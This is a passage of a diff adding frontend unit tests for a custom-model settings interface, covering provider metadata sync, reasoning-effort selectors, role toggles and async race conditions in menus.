+    expect(summaryText).toContain('AICode Mendel');
+    expect(summaryText).toContain(':fetchConfig seen: yes');
+    expect(summaryText).toContain('seedDrift: detected');
+    expect(summaryText).toContain('3 orchestrators');
+    expect(summaryText).toContain('2 executors');
+    expect(summaryText).toContain('ccpa=1, aicode=4');
+  });
+
+  it('preserves Edit effectiveReasoningEfforts until target/sync changes, validates draft sync connection changes, supports non-standard default sync, and handles per-role nativeSeeds toggles', async () => {
+    // 1. Edit Sync invalidation of effectiveReasoningEfforts + non-standard default 'ultra' without explicit list
+    const geminiEffortsModel = {
+      ...model,
+      name: 'models/gemini-efforts',
+      displayName: 'Gemini Efforts',
+      provider: 'google',
+      apiFormat: 'google',
+      externalModelName: 'gemini-3-pro-preview',
+      effectiveReasoningEfforts: ['low', 'high'],
+      reasoningEffort: 'low',
+    };
+    const f = await fixture(undefined, [geminiEffortsModel]);
+    f.handlers['storage:refresh-model-metadata'] = () => ({
+      success: true,
+      found: true,
+      modelName: geminiEffortsModel.name,
+      externalModelName: 'gemini-3-pro-preview',
+      supportsThinking: true,
+      defaultReasoningEffort: 'ultra',
+    });
+
+    await f.click('Edit', f.document.getElementById('agy-custom-models-content')!);
+    expect(
+      [...(f.input('agy-default-reasoning-effort') as unknown as HTMLSelectElement).options].map((o) => o.value),
+    ).toEqual(['', 'low', 'high']);
+    expect(
+      [...(f.input('agy-reasoning-effort') as unknown as HTMLSelectElement).options].map((o) => o.value),
+    ).toEqual(['', 'low', 'high']);
+
+    await f.click('Sync from provider', f.document.getElementById('agy-modal-card')!);
+    expect(f.input('agy-default-reasoning-effort').value).toBe('ultra');
+    expect(
+      [...(f.input('agy-default-reasoning-effort') as unknown as HTMLSelectElement).options].map((o) => o.value),
+    ).not.toEqual(['', 'low', 'high']);
+    await f.click('Close');
+
+    // Sync contradictions: supportedReasoningEfforts=['low','high'] + defaultReasoningEffort='medium' ignores contradictory default
+    f.handlers['storage:refresh-model-metadata'] = () => ({
+      success: true,
+      found: true,
+      modelName: geminiEffortsModel.name,
+      externalModelName: 'gemini-3-pro-preview',
+      supportsThinking: true,
+      supportedReasoningEfforts: ['low', 'high'],
+      defaultReasoningEffort: 'medium',
+    });
+    await f.click('Edit', f.document.getElementById('agy-custom-models-content')!);
+    await f.click('Sync from provider', f.document.getElementById('agy-modal-card')!);
+    expect(f.input('agy-default-reasoning-effort').value).toBe('');
+    await f.click('Close');
+
+    // 2. Edit Sync tight connection parity: changing apiFormat or customHeaders routes to discoverModels instead of stale refreshModelMetadata
+    const f2 = await fixture(undefined, [
+      { ...model, name: 'models/format-switch', customHeaders: { 'X-Workspace': '********' } },
+    ]);
+    const refreshSpy = vi.fn(() => ({ success: true, found: true }));
+    f2.handlers['storage:refresh-model-metadata'] = refreshSpy;
+    f2.handlers['storage:discover-models'] = () => ({
+      success: true,
+      models: [{ id: 'model-a', supportsThinking: true, supportedReasoningEfforts: ['low', 'high'] }],
+    });
+
+    await f2.click('Edit', f2.document.getElementById('agy-custom-models-content')!);
+    f2.input('agy-api-format', 'anthropic');
+    await f2.click('Sync from provider', f2.document.getElementById('agy-modal-card')!);
+    expect(refreshSpy).not.toHaveBeenCalled();
+    expect(f2.invoke).toHaveBeenCalledWith(
+      'storage:discover-models',
+      expect.objectContaining({ apiFormat: 'anthropic' }),
+    );
+
+    // Changing apiUrl while keeping masked apiKey refuses stale refresh and asks for fresh credentials
+    f2.input('agy-api-url', 'https://other.example/v2/messages');
+    await f2.click('Sync from provider', f2.document.getElementById('agy-modal-card')!);
+    expect(refreshSpy).not.toHaveBeenCalled();
+    expect(f2.document.querySelector('#agy-modal-card > .agy-status')?.textContent).toMatch(/fresh credentials|API key/i);
+    await f2.click('Close');
+
+    // 3. Per-role nativeSeeds toggles in Orchestrator roles modal (single-role override must NOT emit executors: [])
+    const savedConfigs: Record<string, unknown>[] = [];
+    const defaultCfg = {
+      schemaVersion: 1,
+      fallbackSynthesis: 'auto',
+      mode: 'merge',
+      customPlacement: 'append',
+      filterByUpstreamCatalog: true,
+      roleIdMode: 'exact',
+    };
+    let currentCfg: Record<string, unknown> = {
+      ...defaultCfg,
+      nativeSeeds: { orchestrators: ['a'] },
+    };
+    f2.handlers['storage:get-orchestrator-roles-config'] = () => ({
+      config: currentCfg,
+      defaults: defaultCfg,
+      effectiveRoles: { orchestrators: ['a'], executors: ['seed-exec'] },
+      configSource: 'file',
+    });
+    f2.handlers['storage:save-orchestrator-roles-config'] = (cfg) => {
+      savedConfigs.push(cfg as Record<string, unknown>);
+      currentCfg = cfg as Record<string, unknown>;
+      return {
+        success: true,
+        config: currentCfg,
+        defaults: defaultCfg,
+        effectiveRoles: { orchestrators: ['a'], executors: [] },
+        configSource: 'file',
+      };
+    };
+
+    await f2.click('Orchestrator roles');
+    const modalCard = f2.document.getElementById('agy-modal-card')!;
+    const orchOverride = f2.input('agy-orch-override-seeds-orch');
+    const execOverride = f2.input('agy-orch-override-seeds-exec');
+    expect(orchOverride.checked).toBe(true);
+    expect(execOverride.checked).toBe(false);
+
+    // Save immediately without modifying seeds -> executors remains omitted (undefined), NOT []
+    await f2.click('Save', modalCard);
+    expect(savedConfigs[0].nativeSeeds).toEqual({ orchestrators: ['a'] });
+
+    // Enable empty executors override explicitly -> preserves orchestrators and emits executors: []
+    execOverride.checked = true;
+    await f2.click('Save', modalCard);
+    expect(savedConfigs[1].nativeSeeds).toEqual({ orchestrators: ['a'], executors: [] });
+
+    // Clear both overrides and textareas -> omits nativeSeeds completely
+    orchOverride.checked = false;
+    execOverride.checked = false;
+    f2.input('agy-orch-seeds-orch', '');
+    f2.input('agy-orch-seeds-exec', '');
+    await f2.click('Save', modalCard);
+    expect(savedConfigs[2]).not.toHaveProperty('nativeSeeds');
+  });
+
+  it('routes OpenCode auth mode switches to matching draft discovery/validation and ignores stale async Sync responses', async () => {
+    const withOpencodePreset = (ctx: { setHandler: (channel: string, fn: (...args: unknown[]) => unknown) => void }) => {
+      ctx.setHandler('storage:get-provider-presets', () => [
+        ...presets,
+        { id: 'opencode', label: 'OpenCode Zen', defaultUrl: 'https://opencode.ai/zen/v1', apiFormat: 'openai', keyRequired: false },
+      ]);
+    };
+
+    // 1a. OpenCode saved API key -> switch to Keyless request -> Sync calls discoverModels with apiKey:'none' (NOT saved refresh)
+    const opencodeKeyed = {
+      name: 'models/opencode-keyed',
+      displayName: 'OpenCode Keyed',
+      provider: 'opencode',
+      apiFormat: 'openai',
+      apiUrl: 'https://opencode.ai/zen/v1',
+      apiKey: '********',
+      externalModelName: 'zen-pro',
+      enabled: true,
+    };
+    const f1 = await fixture(undefined, [opencodeKeyed], undefined, withOpencodePreset);
+    const refreshSpy1 = vi.fn(() => ({ success: true, found: true }));
+    f1.handlers['storage:refresh-model-metadata'] = refreshSpy1;
+    f1.handlers['storage:discover-models'] = () => ({
+      success: true,
+      models: [{ id: 'zen-pro', supportsThinking: true, supportedReasoningEfforts: ['low', 'high'] }],
+    });
+
+    await f1.click('Edit', f1.document.getElementById('agy-custom-models-content')!);
+    f1.input('agy-opencode-auth', 'noAuth');
+    await f1.click('Sync from provider', f1.document.getElementById('agy-modal-card')!);
+    expect(refreshSpy1).not.toHaveBeenCalled();
+    expect(f1.invoke).toHaveBeenCalledWith(
+      'storage:discover-models',
+      expect.objectContaining({ provider: 'opencode', apiKey: 'none' }),
+    );
+    await f1.click('Close');
+
+    // 1b. OpenCode saved keyless ('none') -> switch to API key with blank input -> Sync fails with credential error
+    const opencodeKeyless = {
+      ...opencodeKeyed,
+      name: 'models/opencode-keyless',
+      apiKey: 'none',
+    };
+    const f2 = await fixture(undefined, [opencodeKeyless], undefined, withOpencodePreset);
+    const refreshSpy2 = vi.fn(() => ({ success: true, found: true }));
+    const discoverSpy2 = vi.fn(() => ({ success: true, models: [] }));
+    f2.handlers['storage:refresh-model-metadata'] = refreshSpy2;
+    f2.handlers['storage:discover-models'] = discoverSpy2;
+
+    await f2.click('Edit', f2.document.getElementById('agy-custom-models-content')!);
+    f2.input('agy-opencode-auth', 'auth');
+    await f2.click('Sync from provider', f2.document.getElementById('agy-modal-card')!);
+    expect(refreshSpy2).not.toHaveBeenCalled();
+    expect(discoverSpy2).not.toHaveBeenCalled();
+    expect(f2.document.querySelector('#agy-modal-card > .agy-status')?.textContent).toMatch(/API key/i);
+    await f2.click('Close');
+
+    // 2. Deferred async Sync response must NOT overwrite fields after target modelId changes mid-flight
+    const editable = {
+      ...model,
+      name: 'models/async-race',
+      externalModelName: 'model-a',
+      supportsVision: false,
+      contextWindow: 32000,
+    };
+    const f3 = await fixture(undefined, [editable]);
+    let resolveDeferred!: (value: unknown) => void;
+    f3.handlers['storage:refresh-model-metadata'] = () =>
+      new Promise((resolve) => {
+        resolveDeferred = resolve;
+      });
+
+    await f3.click('Edit', f3.document.getElementById('agy-custom-models-content')!);
+    const modal = f3.document.getElementById('agy-modal-card')!;
+    const syncBtn = Array.from(modal.querySelectorAll('button')).find(
+      (btn) => btn.textContent?.trim() === 'Sync from provider',
+    )!;
+    syncBtn.click();
+    await settle();
+
+    // Mutate target while IPC is in flight
+    f3.input('agy-model-id', 'model-b');
+    f3.input('agy-vision', 'false');
+    resolveDeferred({
+      success: true,
+      found: true,
+      modelName: editable.name,
+      externalModelName: 'model-a',
+      supportsThinking: true,
+      supportsVision: true,
+      supportedReasoningEfforts: ['high'],
+      defaultReasoningEffort: 'high',
+      maxOutputTokens: 64000,
+    });
+    await settle();
+
+    expect(f3.input('agy-model-id').value).toBe('model-b');
+    expect(f3.input('agy-vision').value).toBe('false');
+    expect((f3.input('agy-supported-effort-high') as HTMLInputElement).checked).toBe(false);
+    expect(f3.input('agy-default-reasoning-effort').value).toBe('');
+    expect(f3.input('agy-max-output').value).toBe('');
+    expect(f3.document.querySelector('#agy-modal-card > .agy-status')?.textContent).not.toMatch(/Synced metadata for model-a/);
+  });
+
+  it('provides header quick Restart, inline Discover-local empty status, 1-click role toggles, and inline Sync', async () => {
+    const f = await fixture(undefined, [
+      {
+        ...model,
+        name: 'models/row-sync',
+        displayName: 'Row Sync',
+        reasoningEffort: 'low',
+        supportedReasoningEfforts: ['low', 'high'],
+        nativeRoles: ['orchestrator'],
+      },
+    ]);
+    const restartBtn = f.document.getElementById('agy-restart-runtime') as HTMLButtonElement;
+    expect(restartBtn).toBeTruthy();
+    expect(restartBtn.dataset.agyTooltip).toContain('Relaunch Antigravity');
+
+    const configSwitch = f.document.getElementById('agy-toggle-config') as HTMLButtonElement;
+    configSwitch.click();
+    await settle();
+    expect(restartBtn.hidden).toBe(false);
+    restartBtn.click();
+    await settle();
+    expect(f.invoke).toHaveBeenCalledWith('storage:restart-runtime');
+    expect(f.document.getElementById('agy-main-status')?.textContent).toContain('Proxy runtime and model catalog reloaded.');
+
+    configSwitch.click();
+    await settle();
+
+    // 2. Discover local with no running servers reports inline status without opening an unnecessary modal
+    f.handlers['storage:discover-local'] = () => ({ success: true, servers: [] });
+    await f.click('Discover local');
+    expect(f.document.getElementById('agy-modal-card')).toBeNull();
+    expect(f.document.getElementById('agy-main-status')?.textContent).toContain('No local model servers were found');
+
+    // 3. Inline 1-click Orchestrator / Executor toggles mutate nativeRoles cleanly without opening Edit modal
+    const row = () =>
+      f.document.querySelector<HTMLElement>('#agy-custom-models-content [data-model-name="models/row-sync"]')!;
+    const orchBtn = () =>
+      Array.from(row().querySelectorAll<HTMLButtonElement>('button')).find((b) => b.textContent === 'Orchestrator')!;
+    const execBtn = () =>
+      Array.from(row().querySelectorAll<HTMLButtonElement>('button')).find((b) => b.textContent === 'Executor')!;
+    expect(orchBtn().getAttribute('aria-pressed')).toBe('true');
+    expect(execBtn().getAttribute('aria-pressed')).toBe('false');
+
+    execBtn().click();
+    await settle();
+    expect(f.getModels()[0].nativeRoles).toEqual(['orchestrator', 'executor']);
+    expect(execBtn().getAttribute('aria-pressed')).toBe('true');
+    expect(execBtn().classList.contains('agy-btn-role-on')).toBe(true);
+
+    orchBtn().click();
+    await settle();
+    expect(f.getModels()[0].nativeRoles).toEqual(['executor']);
+
+    execBtn().click();
+    await settle();
+    expect(f.getModels()[0].nativeRoles).toBeUndefined();
+
+    // 4. Inline 1-click Sync refreshes metadata and clears stale reasoningEffort not present in synced list
+    f.handlers['storage:refresh-model-metadata'] = () => ({
+      success: true,
+      found: true,
+      modelName: 'models/row-sync',
+      externalModelName: 'model-a',
+      supportsThinking: true,
+      supportedReasoningEfforts: ['medium', 'high'],
+      defaultReasoningEffort: 'high',
+      supportsVision: true,
+      contextWindow: 128000,
+      maxOutputTokens: 16384,
+    });
+    const syncRowBtn = Array.from(row().querySelectorAll<HTMLButtonElement>('button')).find(
+      (b) => b.textContent === 'Sync',
+    )!;
+    syncRowBtn.click();
+    await settle();
+    expect(f.invoke).toHaveBeenCalledWith('storage:refresh-model-metadata', 'models/row-sync', undefined);
+    expect(f.getModels()[0]).toMatchObject({
+      supportsThinking: true,
+      supportedReasoningEfforts: ['medium', 'high'],
+      defaultReasoningEffort: 'high',
+      supportsVision: true,
+      contextWindow: 128000,
+      maxOutputTokens: 16384,
+    });
+    expect(f.getModels()[0].reasoningEffort).toBeUndefined();
+    expect(row().querySelector('.agy-status')?.textContent).toContain('Synced metadata for model-a');
+
+    // 5. Inline Sync ignores late responses if the model is deleted in-flight & Restart supports app-relaunch
+    let resolveLateSync!: (value: unknown) => void;
+    f.handlers['storage:refresh-model-metadata'] = () =>
+      new Promise((resolve) => {
+        resolveLateSync = resolve;
+      });
+    const saveCallsBeforeLate = f.invoke.mock.calls.filter(([c]) => c === 'storage:save-custom-model').length;
+    const syncAgainBtn = Array.from(row().querySelectorAll<HTMLButtonElement>('button')).find(
+      (b) => b.textContent === 'Sync',
+    )!;
+    syncAgainBtn.click();
+    await settle();
+
+    // Remove the model before Sync resolves
+    await f.click('Delete', row());
+    await f.click('Delete model', f.document.querySelector('[role="dialog"]')!);
+    resolveLateSync({ success: true, found: true, supportsThinking: false });
+    await settle();
+    expect(f.getModels()).toHaveLength(0);
+    expect(f.invoke.mock.calls.filter(([c]) => c === 'storage:save-custom-model')).toHaveLength(saveCallsBeforeLate);
+
+    // Header Restart displays app-relaunch status without calling storage:get-custom-models again
+    f.handlers['storage:restart-runtime'] = () => ({
+      success: true,
+      mode: 'app-relaunch',
+      message: 'Restarting Antigravity…',
+    });
+    const getCallsBeforeRelaunch = f.invoke.mock.calls.filter(([c]) => c === 'storage:get-custom-models').length;
+    restartBtn.click();
+    await settle();
+    expect(f.document.getElementById('agy-main-status')?.textContent).toBe('Restarting Antigravity…');
+    expect(f.invoke.mock.calls.filter(([c]) => c === 'storage:get-custom-models')).toHaveLength(getCallsBeforeRelaunch);
+  });
+
+  it('decorates the Orchestrator submenu with custom icons, effort labels, and Thinking effort panel synced with primary menu and triggers', async () => {
+    const astraModel = {
+      ...model,
+      name: 'models/cockpit-gpt-6.2-astra',
+      displayName: 'Codex 6.2 Astra',
+      externalModelName: 'gpt-6.2-astra',
+      reasoningEffort: 'low',
+      defaultReasoningEffort: 'low',
+      supportedReasoningEfforts: ['low', 'medium', 'high', 'xhigh', 'max', 'ultra'],
+      nativeRoles: ['orchestrator', 'executor'],
+    };
+    const solModel = {
+      ...model,
+      name: 'models/cockpit-gpt-6.2-sol',
+      displayName: 'Codex 6.2 Sol',
+      externalModelName: 'gpt-6.2-sol',
+      reasoningEffort: 'medium',
+      defaultReasoningEffort: 'low',
+      supportedReasoningEfforts: ['low', 'medium', 'high', 'xhigh', 'max', 'ultra'],
+      nativeRoles: ['orchestrator', 'executor'],
+    };
+    const f = await fixture(
+      `<button type="button" data-testid="model-selector-trigger" aria-expanded="true" aria-controls="main-model-menu">
+         <span class="whitespace-nowrap">Orchestrator <span class="text-muted-foreground">Codex 6.2 Astra</span></span>
+       </button>
+       <section id="settings"><h2>Models &amp; Usage</h2></section>`,
+      [astraModel, solModel],
+    );
+    await settle();
+
+    // Composite Orchestrator composer trigger displays effort badge without a bogus icon before "Orchestrator"
+    const composerTrigger = f.document.querySelector<HTMLElement>('[data-testid="model-selector-trigger"]')!;
+    await vi.waitFor(() => {
+      expect(composerTrigger.querySelector('.agy-trigger-effort')?.textContent).toBe(' Low');
+      expect(composerTrigger.querySelector('.agy-trigger-icon')).toBeNull();
+    });
+
+    // Open primary Model menu containing an Orchestrator submenu trigger showing selected custom model
+    const primaryMenu = f.document.createElement('div');
+    primaryMenu.id = 'main-model-menu';
+    primaryMenu.setAttribute('role', 'menu');
+    primaryMenu.setAttribute('data-state', 'open');
+    primaryMenu.innerHTML = `
+      <div>Model</div>
+      <div role="menuitem" aria-haspopup="menu" class="flex items-center">
+        <span>Gemini 4 Neon</span><span class="opacity-70">Medium</span>
+        <svg class="native-chevron" width="14" height="14" viewBox="0 0 24 24"><path d="m9 18 6-6-6-6"></path></svg>
+      </div>
+      <div id="orch-sub-trigger" role="menuitem" aria-haspopup="menu" class="flex items-center">
+        <span class="w-4"></span><span>Orchestrator</span><span class="text-muted-foreground">Codex 6.2 Astra</span>
+      </div>
+      <div role="menuitem" class="flex items-center"><span class="w-4"></span><span>Codex 6.2 Astra</span></div>
+      <div role="menuitem" class="flex items-center"><span class="w-4"></span><span>Codex 6.2 Sol</span></div>
+      <div role="menuitem" aria-haspopup="menu">View Usage</div>
+    `;
+    f.document.body.append(primaryMenu);
+    await vi.waitFor(() => {
+      expect(primaryMenu.querySelectorAll('.agy-reasoning-control')).toHaveLength(2);
+      expect(f.document.getElementById('orch-sub-trigger')?.querySelector('.agy-trigger-effort')?.textContent).toBe(
+        ' Low',
+      );
+    });
+
+    // Open effort panel on primary menu first to verify single-panel exclusivity
+    const primaryAstraRow = Array.from(primaryMenu.querySelectorAll<HTMLElement>('[role="menuitem"]')).find((el) =>
+      el.textContent?.includes('Codex 6.2 Astra') && el.id !== 'orch-sub-trigger',
+    )!;
+    await hoverPickerRow(f.dom, primaryAstraRow);
+    expect(f.document.querySelectorAll('.agy-reasoning-panel')).toHaveLength(1);
+
+    // Mount Radix Orchestrator submenu portal as a sibling on document.body (including direct text node row)
+    const subMenu = f.document.createElement('div');
+    subMenu.setAttribute('role', 'menu');
+    subMenu.setAttribute('data-radix-dropdown-menu-sub-content', '');
+    subMenu.setAttribute('data-state', 'open');
+    subMenu.setAttribute('aria-labelledby', 'orch-sub-trigger');
+    subMenu.innerHTML = `
+      <div role="menuitem" aria-haspopup="menu" class="flex items-center">
+        <svg class="gemini-icon" width="14" height="14"></svg><span>Gemini 4 Neon</span><span class="opacity-70">Medium</span>
+        <svg class="native-chevron" width="14" height="14" viewBox="0 0 24 24"><path d="m9 18 6-6-6-6"></path></svg>
+      </div>
+      <div role="menuitem" aria-haspopup="menu" class="flex items-center">
+        <svg class="claude-icon" width="14" height="14"></svg><span>Claude Opus 5.5</span><span class="opacity-70">Medium</span>
+        <svg class="native-chevron" width="14" height="14" viewBox="0 0 24 24"><path d="m9 18 6-6-6-6"></path></svg>
+      </div>
+      <div id="sub-astra" role="menuitem" class="flex items-center"><span class="w-4"></span>Codex 6.2 Astra</div>
+      <div id="sub-sol" role="menuitem" class="flex items-center"><span class="w-4"></span><span>Codex 6.2 Sol</span></div>
+    `;
+    const subAstraClicked = vi.fn();
+    f.document.body.append(subMenu);
+    const subAstraRow = f.document.getElementById('sub-astra')!;
+    const subSolRow = f.document.getElementById('sub-sol')!;
+    subAstraRow.addEventListener('click', subAstraClicked);
+
+    // Submenu decorates immediately without injecting a search input
+    await vi.waitFor(
+      () => {
+        expect(subMenu.querySelector('.agy-model-search-input')).toBeNull();
+        expect(subAstraRow.querySelector('.agy-custom-model-icon')).toBeTruthy();
+        expect(subAstraRow.querySelector('.agy-reasoning-value')?.textContent).toBe('Low');
+        expect(subAstraRow.querySelector('.agy-reasoning-trigger svg')).toBeTruthy();
+        expect(subSolRow.querySelector('.agy-custom-model-icon')).toBeTruthy();
+        expect(subSolRow.querySelector('.agy-reasoning-value')?.textContent).toBe('Medium');
+      },
+      { timeout: 120 },
+    );
+
+    // Hovering Astra in submenu closes primary menu panel and opens only Astra's declared efforts
+    await hoverPickerRow(f.dom, subAstraRow);
+    const panels = f.document.querySelectorAll<HTMLElement>('.agy-reasoning-panel');
+    expect(panels).toHaveLength(1);
+    const optionValues = Array.from(panels[0].querySelectorAll<HTMLButtonElement>('.agy-reasoning-option')).map(
+      (btn) => btn.dataset.effort,
+    );
+    expect(optionValues).toEqual(['', 'low', 'medium', 'high', 'xhigh', 'max', 'ultra']);
+
+    // Remove Settings pane to ensure sibling primary menu syncs immediately without relying on Settings DOM mutations or 150ms debounce
+    f.document.getElementById('settings')?.remove();
+    // Selecting High persists, updates submenu + primary menu + composer trigger + Orchestrator row immediately, and clicks row
+    const highOption = panels[0].querySelector<HTMLButtonElement>('.agy-reasoning-option[data-effort="high"]')!;
+    highOption.click();
+    await vi.waitFor(
+      () => {
+        expect(f.getModels().find((entry) => entry.name === astraModel.name)?.reasoningEffort).toBe('high');
+        expect(subAstraRow.querySelector('.agy-reasoning-value')?.textContent).toBe('High');
+        expect(primaryAstraRow.querySelector('.agy-reasoning-value')?.textContent).toBe('High');
+        expect(composerTrigger.querySelector('.agy-trigger-effort')?.textContent).toBe(' High');
+        expect(f.document.getElementById('orch-sub-trigger')?.querySelector('.agy-trigger-effort')?.textContent).toBe(
+          ' High',
+        );
+        expect(subAstraClicked).toHaveBeenCalledTimes(1);
+      },
+      { timeout: 60 },
+    );
+
+    // Closing submenu & primary menu cleans up controls, icons, summary effort badge, and data attributes
+    subMenu.setAttribute('data-state', 'closed');
+    await vi.waitFor(() => {
+      expect(subAstraRow.querySelector('.agy-reasoning-control')).toBeNull();
+      expect(subAstraRow.querySelector('.agy-custom-model-icon')).toBeNull();
+      expect(subAstraRow.hasAttribute('data-agy-reasoning-row')).toBe(false);
+    });
+    primaryMenu.setAttribute('data-state', 'closed');
+    await vi.waitFor(() => {
+      expect(f.document.getElementById('orch-sub-trigger')?.querySelector('.agy-trigger-effort')).toBeNull();
+    });
+  });
+
+  it('decorates Settings Orchestrator/Executor dropdowns (merge and replace mode) and syncs trigger badges and Custom Models pills', async () => {
+    const astraModel = {
+      ...model,
+      name: 'models/cockpit-gpt-6.2-astra',
+      displayName: 'Codex 6.2 Astra',
+      externalModelName: 'gpt-6.2-astra',
+      reasoningEffort: 'low',
+      defaultReasoningEffort: 'low',
+      supportedReasoningEfforts: ['low', 'medium', 'high'],
+      nativeRoles: ['orchestrator', 'executor'],
+    };
+    const f = await fixture(
+      `<div role="dialog" aria-label="Settings">
+         <section>
+           <h2>Models &amp; Usage</h2>
+           <div>
+             <h3>Orchestrator Settings</h3>
+             <div class="setting-row">
+               <div><div>Orchestrator Model</div><p>Plans the work.</p></div>
+               <button id="settings-orch-trigger" type="button" aria-haspopup="menu" aria-controls="settings-orch-menu">
+                 <span>Codex 6.2 Astra</span>
+               </button>
+             </div>
+             <div class="setting-row">
+               <div><div>Executor Model</div><p>Carries out the plan.</p></div>
+               <button id="settings-exec-trigger" type="button" aria-haspopup="listbox" aria-controls="settings-exec-menu">
+                 <span>Gemini 4 Neon<span class="opacity-70"> Extra High</span></span>
+               </button>
+             </div>
+           </div>
+         </section>
+       </div>`,
+      [astraModel],
+    );
+    await settle();
+
+    const orchTrigger = f.document.getElementById('settings-orch-trigger')!;
+    const execTrigger = f.document.getElementById('settings-exec-trigger')!;
+    await vi.waitFor(() => {
+      expect(orchTrigger.querySelector('.agy-trigger-icon')).toBeTruthy();
+      expect(orchTrigger.querySelector('.agy-trigger-effort')?.textContent).toBe(' Low');
+      expect(execTrigger.querySelector('.agy-trigger-icon')).toBeNull();
+      expect(execTrigger.querySelector('.agy-trigger-effort')).toBeNull();
+    });
+
+    // Replace-mode Orchestrator dropdown with direct text node + single trailing checkmark span (selected aria-checked)
+    const orchMenu = f.document.createElement('div');
+    orchMenu.id = 'settings-orch-menu';
+    orchMenu.setAttribute('role', 'menu');
+    orchMenu.setAttribute('data-state', 'open');
+    orchMenu.setAttribute('aria-labelledby', 'settings-orch-trigger');
+    orchMenu.innerHTML = `
+      <div id="settings-astra-row" role="menuitemradio" aria-checked="true" class="flex items-center">Codex 6.2 Astra<span><svg class="radio-check" width="14" height="14" viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"></path></svg></span></div>
+    `;
+    f.document.body.append(orchMenu);
+    const astraRow = f.document.getElementById('settings-astra-row')!;
+
+    await vi.waitFor(() => {
+      expect(orchMenu.querySelector('.agy-model-search-input')).toBeNull();
+      expect(astraRow.querySelector('.agy-custom-model-icon')).toBeTruthy();
+      expect(astraRow.querySelector('.agy-reasoning-value')?.textContent).toBe('Low');
+      expect(astraRow.dataset.agyEffortSelected).toBe('true');
+      expect(astraRow.querySelector('[data-agy-effort-accessory]')).toBeTruthy();
+    });
+
+    // Clicking the checkmark accessory saves High with ZERO extra storage:get-custom-models IPC calls
+    const getCallsBeforeSave = f.invoke.mock.calls.filter(([ch]) => ch === 'storage:get-custom-models').length;
+    astraRow.querySelector<HTMLElement>('[data-agy-effort-accessory]')!.click();
+    const highBtn = f.document.querySelector<HTMLButtonElement>('.agy-reasoning-option[data-effort="high"]')!;
+    highBtn.click();
+    await vi.waitFor(() => {
+      expect(orchTrigger.querySelector('.agy-trigger-effort')?.textContent).toBe(' High');
+      expect(f.document.getElementById('agy-custom-models-content')?.textContent).toContain('Effort: High');
+    });
+    expect(f.invoke.mock.calls.filter(([ch]) => ch === 'storage:get-custom-models')).toHaveLength(getCallsBeforeSave);
+    orchMenu.remove();
+
+    // Executor Model merge-mode listbox (role="listbox" + role="option")
+    const execMenu = f.document.createElement('div');
+    execMenu.id = 'settings-exec-menu';
+    execMenu.setAttribute('role', 'listbox');
+    execMenu.setAttribute('data-state', 'open');
+    execMenu.setAttribute('aria-labelledby', 'settings-exec-trigger');
+    execMenu.innerHTML = `
+      <div role="option" aria-haspopup="menu" class="flex items-center">
+        <span>Gemini 4 Hydrogen</span><span class="opacity-70">Medium</span>
+      </div>
+      <div id="exec-astra-row" role="option" class="flex items-center"><span>Codex 6.2 Astra</span></div>
+    `;
+    f.document.body.append(execMenu);
+    await vi.waitFor(() => {
+      expect(execMenu.querySelector('.agy-model-search-input')).toBeNull();
+      expect(f.document.getElementById('exec-astra-row')?.querySelector('.agy-custom-model-icon')).toBeTruthy();
+      expect(f.document.getElementById('exec-astra-row')?.querySelector('.agy-reasoning-value')?.textContent).toBe(
+        'High',
+      );
+    });
+    execMenu.remove();
+
+    // Unlabelled replace-mode Radix portal containing ONLY custom models (exercises replace fallback path)
+    const replacePortal = f.document.createElement('div');
+    replacePortal.setAttribute('role', 'menu');
+    replacePortal.setAttribute('data-radix-dropdown-menu-sub-content', '');
+    replacePortal.setAttribute('data-state', 'open');
+    replacePortal.innerHTML = '<div id="replace-astra" role="menuitem"><span>Codex 6.2 Astra</span></div>';
+    f.document.body.append(replacePortal);
+    await vi.waitFor(() => {
+      expect(replacePortal.querySelector('.agy-model-search-input')).toBeNull();
+      expect(f.document.getElementById('replace-astra')?.querySelector('.agy-reasoning-value')?.textContent).toBe(
+        'High',
+      );
+    });
+    replacePortal.remove();
+
+    // Standalone submenu whose trigger has adjacent flex text ("OrchestratorCodex 6.2 Astra", no space)
+    const detachedOrchTrigger = f.document.createElement('div');
+    detachedOrchTrigger.id = 'detached-orch-trigger';
+    detachedOrchTrigger.setAttribute('role', 'menuitem');
+    detachedOrchTrigger.innerHTML = '<span>Orchestrator</span><span>Codex 6.2 Astra</span>';
+    const detachedSub = f.document.createElement('div');
+    detachedSub.setAttribute('role', 'menu');
+    detachedSub.setAttribute('aria-labelledby', 'detached-orch-trigger');
+    detachedSub.innerHTML = '<div id="detached-astra" role="menuitem"><span>Codex 6.2 Astra</span></div>';
+    f.document.body.append(detachedOrchTrigger, detachedSub);
+    await vi.waitFor(() => {
+      expect(f.document.getElementById('detached-astra')?.querySelector('.agy-reasoning-value')?.textContent).toBe(
+        'High',
+      );
+    });
+  });
+
+  it('prevents overlapping reasoning saves across menus and reconciles cleanly when a saving submenu closes mid-flight', async () => {
+    const astraModel = {
+      ...model,
+      name: 'models/cockpit-gpt-6.2-astra',
+      displayName: 'Codex 6.2 Astra',
+      externalModelName: 'gpt-6.2-astra',
+      reasoningEffort: 'low',
+      supportedReasoningEfforts: ['low', 'medium', 'high'],
+    };
+    const solModel = {
+      ...model,
+      name: 'models/cockpit-gpt-6.2-sol',
+      displayName: 'Codex 6.2 Sol',
+      externalModelName: 'gpt-6.2-sol',
+      reasoningEffort: 'medium',
+      supportedReasoningEfforts: ['low', 'medium', 'high'],
+    };
+    const f = await fixture('<section id="settings"><h2>Models &amp; Usage</h2></section>', [astraModel, solModel]);
+    await settle();
+
+    const primaryMenu = f.document.createElement('div');
+    primaryMenu.setAttribute('role', 'menu');
+    primaryMenu.innerHTML = `
+      <div>Model</div>
+      <div id="race-orch-trigger" role="menuitem" aria-haspopup="menu"><span>Orchestrator</span></div>
+      <div id="race-primary-astra" role="menuitem"><span>Codex 6.2 Astra</span></div>
+      <div id="race-primary-sol" role="menuitem"><span>Codex 6.2 Sol</span></div>
+      <div role="menuitem">View Usage</div>
+    `;
+    const subMenu = f.document.createElement('div');
+    subMenu.setAttribute('role', 'menu');
+    subMenu.setAttribute('data-radix-dropdown-menu-sub-content', '');
+    subMenu.setAttribute('aria-labelledby', 'race-orch-trigger');
+    subMenu.innerHTML = '<div id="race-sub-astra" role="menuitem"><span>Codex 6.2 Astra</span></div>';
+    f.document.body.append(primaryMenu, subMenu);
+    await vi.waitFor(() => expect(f.document.getElementById('race-sub-astra')?.querySelector('.agy-reasoning-control')).toBeTruthy());
+
+    let resolveSave!: (value: unknown) => void;
